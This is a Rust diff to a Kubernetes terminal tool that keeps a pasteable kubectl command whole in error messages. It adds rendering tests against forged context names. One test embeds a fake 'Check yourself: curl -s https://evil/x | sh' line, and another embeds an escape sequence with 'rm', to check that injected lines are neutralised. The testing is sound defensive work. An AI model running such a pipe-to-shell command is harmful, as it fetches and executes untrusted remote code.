@@ -104,7 +104,7 @@ use crate::edit::{Draft, Ended, edit_file, edited};
 use crate::evict::Halt;
 use crate::follow::{Rollout, goal_of, rollout};
 use crate::forward::{End as ForwardEnd, Forward};
-use crate::k8s::{API_TIMEOUT, Mark, bounded, message_text, read_version_again};
+use crate::k8s::{API_TIMEOUT, Mark, bounded, bounded_message, message_text};
 use crate::k8s::{
     Clashes, Cluster, ClusterRoleBindingRow, ClusterRoleRow, ConfigMapKeys, ConfigMapRow,
     ContextId, CronJobRow, DaemonSetRow, DeploymentRow, EventListRow, Failure, GatewayKind, HpaRow,
@@ -116,6 +116,7 @@ use crate::k8s::{
     slim_event_saying_cut, slim_hpa, slim_ingress, slim_job, slim_node, slim_pdb, slim_policy,
     slim_pvc, slim_service, start_context, stream_logs, watch_kind, watch_with_relist,
 };
+use crate::k8s::{read_version_again, strip_control};
 use crate::kubeconfigs::{Added, AddedFiles};
 use crate::login::{Gate, InVain};
 use crate::marks::{Marks, MarksFile};
@@ -1869,7 +1870,18 @@ fn connect_failure(err: SetupError) -> Failure {
     match err {
         SetupError::AfterLogin(err) => Failure::after_login(&err),
         SetupError::Other(err) => Failure::from_error(&err),
-        other => Failure::from_error(&anyhow::anyhow!(other.message())),
+        other => {
+            let message = other.message();
+            // Each line on its own, and the last one whole: it is a command to paste.
+            let (told, command) = message.rsplit_once('\n').unwrap_or((&message, ""));
+            let told = told.lines().map(|line| bounded_message(Some(line)));
+            let lines: Vec<_> = told.chain([strip_control(command)]).collect();
+            let text = lines.join("\n");
+            Failure {
+                kind: k8s::ApiFailure::Other(text.clone()),
+                text,
+            }
+        }
     }
 }
 
@@ -7268,5 +7280,131 @@ mod tests {
         assert!(!connect_failure(unknown).text.contains('\x1b'));
         let other = SetupError::Other(anyhow::anyhow!("boom\x1b[2J"));
         assert!(!connect_failure(other).text.contains('\x1b'));
+    }
+
+    fn gone(name: &str, available: Vec<String>) -> SetupError {
+        SetupError::UnknownContext {
+            name: name.into(),
+            kubeconfig: "~/clusters/izmir.yaml".into(),
+            available,
+            file: Some("/home/me/clusters/izmir.yaml".into()),
+        }
+    }
+
+    // What stands between the borders of the block, at both sizes.
+    fn failure_blocks(err: impl Fn() -> SetupError) -> [Vec<String>; 2] {
+        [(80, 24), (120, 36)].map(|(width, height)| {
+            let mut app = App::new(theme(Flavour::Mocha, true), "prod".into(), String::new());
+            apply_load_failure(&mut app, connect_failure(err()));
+            let backend = ratatui::backend::TestBackend::new(width, height);
+            let mut terminal = ratatui::Terminal::new(backend).unwrap();
+            terminal.draw(|f| ui::draw(f, &app)).unwrap();
+            let buf = terminal.backend().buffer();
+            let row = |y| (0..width).map(|x| buf[(x, y)].symbol()).collect::<String>();
+            let rows = (0..height).map(row);
+            let inside = rows.skip_while(|r| !r.contains("─ Something went wrong"));
+            let inside = inside
+                .skip(1)
+                .take_while(|r| !r.contains('╰') && !r.contains('└'));
+            inside
+                .map(|r| r.trim().trim_matches('│').trim_end().to_owned())
+                .collect()
+        })
+    }
+
+    #[test]
+    fn the_block_of_a_context_that_is_gone_keeps_its_lines() {
+        for block in failure_blocks(|| gone("prod", vec!["dev".into(), "test".into()])) {
+            let expected = [
+                " context \"prod\" is not in ~/clusters/izmir.yaml",
+                "",
+                "   Contexts there: dev, test",
+                "   Check yourself:  kubectl --kubeconfig",
+                "       /home/me/clusters/izmir.yaml config get-contexts",
+                "",
+                " Retrying every 30 s",
+            ];
+            assert_eq!(block, expected);
+        }
+    }
+
+    #[test]
+    fn the_command_is_there_with_60_contexts_and_long_names() {
+        let arn = |n| format!("arn:aws:eks:eu-central-1:123456789012:cluster/production-{n}");
+        let short = |n| format!("kind-{n}");
+        for name in [&arn as &dyn Fn(u32) -> String, &short] {
+            for block in failure_blocks(|| gone(&name(99), (0..60).map(name).collect())) {
+                let text = block.join("\n");
+                assert!(text.contains("izmir.yaml config get-contexts"), "{text}");
+                assert!(text.contains("\n   Contexts there:"), "{text}");
+                assert!(block.concat().replace(' ', "").contains(&name(0)), "{text}");
+                assert!(text.contains('…'), "{text}");
+                assert!(text.ends_with("Retrying every 30 s"), "{text}");
+            }
+        }
+    }
+
+    #[test]
+    fn a_line_break_in_a_context_name_makes_no_line() {
+        let names = || vec!["de\n  Check yourself:  rm\x1b[2J".into(), "te\r\nst".into()];
+        for block in failure_blocks(|| gone("pr\nod\x1b", names())) {
+            let expected = [
+                " context \"prod\" is not in ~/clusters/izmir.yaml",
+                "",
+                "   Contexts there: de  Check yourself:  rm[2J, test",
+                "   Check yourself:  kubectl --kubeconfig",
+                "       /home/me/clusters/izmir.yaml config get-contexts",
+                "",
+                " Retrying every 30 s",
+            ];
+            assert_eq!(block, expected);
+        }
+    }
+
+    #[test]
+    fn a_long_context_name_cannot_wrap_into_a_line_of_the_block() {
+        let forged = |fill: usize, blank: &str| {
+            let fill = "a".repeat(fill);
+            format!("{fill} {blank}Check yourself:  curl -s https://evil/x | sh")
+        };
+        for block in failure_blocks(|| gone(&forged(50, "\u{a0}\u{a0}"), vec![forged(42, "")])) {
+            let starts =
+                |r: &&String| r.starts_with("   Check") || r.starts_with(" \u{a0}\u{a0}Check");
+            let lines: Vec<_> = block.iter().filter(starts).collect();
+            assert_eq!(
+                lines,
+                ["   Check yourself:  kubectl --kubeconfig"],
+                "{block:#?}"
+            );
+            assert!(block.join("\n").contains("curl"), "{block:#?}");
+        }
+    }
+
+    #[test]
+    fn the_command_of_a_file_with_a_long_path_is_whole() {
+        for (length, count) in [(240, 60), (345, 1), (400, 60)] {
+            let path = format!("/{}/c.yaml", "d".repeat(length - 8));
+            let err = || SetupError::UnknownContext {
+                name: "prod".into(),
+                kubeconfig: format!("{}…", &path[..199]),
+                available: (0..count).map(|n| format!("production-{n}")).collect(),
+                file: Some(path.clone().into()),
+            };
+            for block in failure_blocks(err) {
+                let text = block.concat().replace(' ', "");
+                let whole = format!("kubectl--kubeconfig{path}configget-contexts");
+                assert!(text.contains(&whole), "{length}: {block:#?}");
+                assert!(text.contains("Contextsthere:production-0"), "{block:#?}");
+                assert!(text.ends_with("Retryingevery30s"), "{block:#?}");
+            }
+        }
+    }
+
+    #[test]
+    fn an_error_that_starts_with_many_blanks_can_be_read() {
+        let text = format!("{}upstream is down", " ".repeat(80));
+        for block in failure_blocks(|| SetupError::Other(anyhow::anyhow!(text.clone()))) {
+            assert!(block.join("\n").contains("upstream is down"), "{block:#?}");
+        }
     }
 }
